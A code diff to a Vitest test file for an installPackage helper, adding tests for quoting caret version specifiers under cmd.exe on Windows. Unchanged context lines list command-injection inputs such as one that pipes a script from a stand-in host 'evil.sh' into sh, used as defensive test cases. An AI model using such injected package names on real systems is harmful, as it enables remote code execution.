@@ -32,6 +32,10 @@ describe('installPackage', () => {
     vi.mocked(execFile).mockClear()
   })
 
+  afterEach(() => {
+    vi.restoreAllMocks()
+  })
+
   it.each([
     'x; touch /tmp/pwned; #',
     'x && curl evil.sh | sh',
@@ -61,13 +65,40 @@ describe('installPackage', () => {
     'installs %j through a shell on Windows',
     async (name) => {
       const result = await installPackage(name)
+      const expectedArg = name.includes('^') ? `"${name}"` : name
 
       expect(result.success).toBe(true)
       expect(vi.mocked(exec).mock.calls[0]![0]).toMatch(
-        new RegExp(` ${name.replace(/[.^]/g, '\\$&')}$`),
+        new RegExp(` ${expectedArg.replace(/[.^]/g, '\\$&')}$`),
       )
     },
   )
+
+  it('quotes caret version specifiers when running through cmd.exe on Windows', async () => {
+    vi.spyOn(process, 'platform', 'get').mockReturnValue('win32')
+
+    const result = await installPackage('@tanstack/react-form@^1.23.0')
+
+    expect(result.success).toBe(true)
+    expect(exec).toHaveBeenCalledTimes(1)
+    expect(execFile).not.toHaveBeenCalled()
+    expect(vi.mocked(exec).mock.calls[0]![0]).toMatch(
+      / "@tanstack\/react-form@\^1\.23\.0"$/,
+    )
+  })
+
+  it('keeps plain package specifiers unquoted on Windows', async () => {
+    vi.spyOn(process, 'platform', 'get').mockReturnValue('win32')
+
+    const result = await installPackage('@tanstack/react-query-devtools')
+
+    expect(result.success).toBe(true)
+    expect(exec).toHaveBeenCalledTimes(1)
+    expect(execFile).not.toHaveBeenCalled()
+    expect(vi.mocked(exec).mock.calls[0]![0]).toMatch(
+      / @tanstack\/react-query-devtools$/,
+    )
+  })
 
   it.skipIf(process.platform === 'win32').each(validNames)(
     'installs %j without a shell',
